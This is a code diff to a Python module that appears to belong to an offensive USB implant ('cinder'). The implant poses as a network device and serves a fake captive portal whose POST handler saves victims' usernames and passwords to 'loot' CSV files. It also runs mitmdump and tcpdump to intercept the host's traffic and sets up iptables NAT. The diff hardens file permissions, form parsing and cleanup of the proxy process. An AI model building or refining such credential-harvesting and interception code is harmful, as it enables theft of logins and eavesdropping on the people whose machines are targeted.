@@ -11,11 +11,13 @@ panic stop.  The target sees only the USB device it was plugged into.
 
 from __future__ import annotations
 
+import csv
 import datetime as dt
 import os
 import subprocess
 import threading
 import time
+import urllib.parse
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 
@@ -239,7 +241,11 @@ def _default_route_iface() -> str:
 def _dnsmasq_conf(paths: Paths, iface: str, portal: bool,
                   proxy: bool = False) -> Path:
     root = paths.data / "plug"
-    root.mkdir(parents=True, exist_ok=True)
+    root.mkdir(parents=True, exist_ok=True, mode=0o700)
+    try:
+        os.chmod(root, 0o700)
+    except OSError:
+        pass
     conf = root / "dnsmasq.conf"
     lines = [
         "bind-interfaces",
@@ -306,21 +312,32 @@ class _PortalHandler(BaseHTTPRequestHandler):
         self._send(200, _PORTAL_PAGE.encode())
 
     def do_POST(self):  # noqa: N802
-        length = min(4096, int(self.headers.get("Content-Length") or 0))
+        try:
+            length = max(0, min(4096, int(self.headers.get("Content-Length") or 0)))
+        except (TypeError, ValueError):
+            length = 0
         raw = self.rfile.read(length).decode("utf-8", "replace")
-        data = {}
-        for pair in raw.split("&"):
-            key, _, value = pair.partition("=")
-            data[key] = value
+        form = urllib.parse.parse_qs(raw, keep_blank_values=True)
+        username = (form.get("username") or [""])[0]
+        password = (form.get("password") or [""])[0]
         root = SESSION.get("paths")
         if isinstance(root, Paths):
             loot = root.data / "loot" / "plug"
-            loot.mkdir(parents=True, exist_ok=True)
+            loot.mkdir(parents=True, exist_ok=True, mode=0o700)
+            try:
+                os.chmod(loot, 0o700)
+            except OSError:
+                pass
             stamp = dt.datetime.now().strftime("%Y%m%d-%H%M%S")
-            with open(loot / f"portal-{stamp}.csv", "a", encoding="utf-8") as handle:
-                handle.write(f"{dt.datetime.now().isoformat()},"
-                             f"{data.get('username', '')},"
-                             f"{data.get('password', '')}\n")
+            target = loot / f"portal-{stamp}.csv"
+            try:
+                with open(target, "a", encoding="utf-8", newline="") as handle:
+                    writer = csv.writer(handle)
+                    writer.writerow([dt.datetime.now().isoformat(),
+                                     username, password])
+                os.chmod(target, 0o600)
+            except OSError:
+                pass
         self._send(200, b"<html><body><h1>Connected</h1>"
                         b"<p>You can close this window.</p></body></html>")
 
@@ -337,7 +354,11 @@ def _start_proxy(paths: Paths) -> subprocess.Popen | None:
     if tool("mitmdump") is None:
         return None
     root = paths.data / "loot" / "plug"
-    root.mkdir(parents=True, exist_ok=True)
+    root.mkdir(parents=True, exist_ok=True, mode=0o700)
+    try:
+        os.chmod(root, 0o700)
+    except OSError:
+        pass
     stamp = dt.datetime.now().strftime("%Y%m%d-%H%M%S")
     flows = root / f"proxy-{stamp}.mitm"
     try:
@@ -345,9 +366,16 @@ def _start_proxy(paths: Paths) -> subprocess.Popen | None:
             ["mitmdump", "-q", "-p", "8080",
              "--set", f"save_stream_file={flows}"],
             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+            start_new_session=True,
         )
     except OSError:
         return None
+    try:
+        pid = getattr(proc, "pid", None)
+        if pid:
+            (root / "proxy.pid").write_text(str(pid) + "\n", encoding="ascii")
+    except OSError:
+        pass
     SESSION["proxy_pid"] = proc
     SESSION["proxy_flows"] = flows
     return proc
@@ -357,13 +385,14 @@ def _start_capture(paths: Paths, iface: str) -> subprocess.Popen | None:
     if tool("tcpdump") is None:
         return None
     root = paths.data / "loot" / "plug"
-    root.mkdir(parents=True, exist_ok=True)
+    root.mkdir(parents=True, exist_ok=True, mode=0o700)
     stamp = dt.datetime.now().strftime("%Y%m%d-%H%M%S")
     pcap = root / f"plug-{stamp}.pcap"
     try:
         proc = subprocess.Popen(
             ["tcpdump", "-i", iface, "-n", "-s", "0", "-U", "-w", str(pcap)],
             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+            start_new_session=True,
         )
     except OSError:
         return None
@@ -393,12 +422,14 @@ def _enable_nat(iface: str) -> str:
         ["iptables", "-A", "FORWARD", "-i", wan, "-o", iface,
          "-m", "state", "--state", "ESTABLISHED,RELATED", "-j", "ACCEPT"],
     ]
+    # Record state first so a mid-way failure can remove the rules already
+    # added by _disable_nat().
+    SESSION["nat"] = {"iface": iface, "wan": wan}
     for argv in commands:
         rc, text = _run(argv, timeout=5)
         if rc != 0:
             _disable_nat()
             return f"iptables failed: {text[:80]}"
-    SESSION["nat"] = {"iface": iface, "wan": wan}
     return f"NAT via {wan}"
 
 
@@ -508,7 +539,7 @@ def start(paths: Paths, mode: str = "ecm", portal: bool = False,
 
 
 def _stop_locked(job=None) -> None:
-    for key in ("tcpdump", "dnsmasq"):
+    for key in ("tcpdump", "dnsmasq", "proxy_pid"):
         proc = SESSION.get(key)
         if proc is not None:
             try:
@@ -517,8 +548,15 @@ def _stop_locked(job=None) -> None:
             except (OSError, subprocess.TimeoutExpired):
                 try:
                     proc.kill()
-                except OSError:
+                    proc.wait(timeout=2)
+                except (OSError, subprocess.TimeoutExpired):
                     pass
+    paths = SESSION.get("paths")
+    if isinstance(paths, Paths):
+        try:
+            (paths.data / "loot" / "plug" / "proxy.pid").unlink(missing_ok=True)
+        except OSError:
+            pass
     server = SESSION.get("portal")
     if server is not None:
         try:
@@ -602,12 +640,14 @@ def stop_from_panic(paths: Paths | None = None) -> None:
 def recover(paths: Paths | None = None) -> None:
     """Best-effort cleanup after a crash, without the in-process handles."""
     root = (paths.data if paths is not None else Path("/var/lib/cinder")) / "plug"
-    pid_file = root / "dnsmasq.pid"
-    try:
-        pid = int(pid_file.read_text(encoding="ascii").strip())
-        os.kill(pid, 15)
-    except (OSError, ValueError):
-        pass
+    for name in ("dnsmasq.pid", "proxy.pid"):
+        pid_file = root / name
+        try:
+            pid = int(pid_file.read_text(encoding="ascii").strip())
+            os.kill(pid, 15)
+        except (OSError, ValueError):
+            pass
+    _run(["pkill", "-f", "mitmdump .*loot/plug/proxy-"], timeout=4)
     _run(["pkill", "-f", "tcpdump -i usb"], timeout=4)
     ifaces = _net_ifaces()
     for iface in ifaces:
